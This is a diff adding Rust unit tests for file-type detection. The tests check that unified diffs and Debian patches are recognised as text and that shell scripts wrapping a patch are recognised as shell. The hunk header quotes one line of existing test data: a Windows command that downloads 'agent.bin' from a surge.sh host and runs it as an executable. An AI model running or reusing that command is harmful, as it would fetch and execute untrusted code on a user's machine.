@@ -228,3 +228,52 @@ cmd /c "curl --location --silent cdn78.surge.sh/agent.bin > a.exe && start /b a.
         FileType::Shell
     );
 }
+
+/// A Debian patch: a description, then C whose braces and semicolons would
+/// otherwise be scored, or typed unknown because it names no language.
+const DEBIAN_PATCH: &[u8] = b"Subject: collected Debian patches\nForwarded: no\n\n--- pkg-1.0.orig/main.c\n+++ pkg-1.0/main.c\n@@ -1,3 +1,4 @@ main()\n #include <stdio.h>\n+#include <syslog.h>\n int main(void) {\n   return 0; }\n";
+
+#[test]
+fn extensionless_unified_diff_is_text() {
+    for name in ["debian-changes", "CVE-2026-1234", "10_fix.dpatch", ""] {
+        let id = FileId::from_path_and_bytes(Path::new(name), DEBIAN_PATCH);
+        assert_eq!(id.file_type(), FileType::Text, "{name}");
+    }
+}
+
+/// C++ streams and shell heredocs inside the patched files are not the patch.
+#[test]
+fn unified_diff_of_shell_or_cpp_is_text() {
+    let diff = b"--- a/x.cc\n+++ b/x.cc\n@@ -1 +1,2 @@\n int x;\n+std::cout << x;\n";
+    let id = FileId::from_path_and_bytes(Path::new("fix-stream"), diff);
+    assert_eq!(id.file_type(), FileType::Text);
+}
+
+#[test]
+fn a_script_carrying_a_patch_is_not_a_diff() {
+    let with_shebang = [
+        b"#!/bin/sh\npatch -p1 <<'EOF'\n".as_slice(),
+        DEBIAN_PATCH,
+        b"EOF\n",
+    ]
+    .concat();
+    let id = FileId::from_path_and_bytes(Path::new("apply"), &with_shebang);
+    assert_eq!(id.file_type(), FileType::Shell);
+
+    let heredoc = [b"patch -p1 <<'EOF'\n".as_slice(), DEBIAN_PATCH, b"EOF\n"].concat();
+    let sniff = Sniff::new(Path::new("apply"), &heredoc);
+    assert!(!unified_diff(&sniff));
+}
+
+#[test]
+fn a_file_header_without_its_hunk_is_not_a_diff() {
+    for text in [
+        b"--- a/x\n+++ b/x\nno hunk\n".as_slice(),
+        b"--- a/x\n@@ -1 +1 @@\n",
+        b"--- a/x\n+++ b/x\n@@ see above @@\n",
+        b"--- a/x\n+++ b/x\n",
+        b"--- a/x",
+    ] {
+        assert!(diff_preamble(text).is_none(), "{}", text.escape_ascii());
+    }
+}
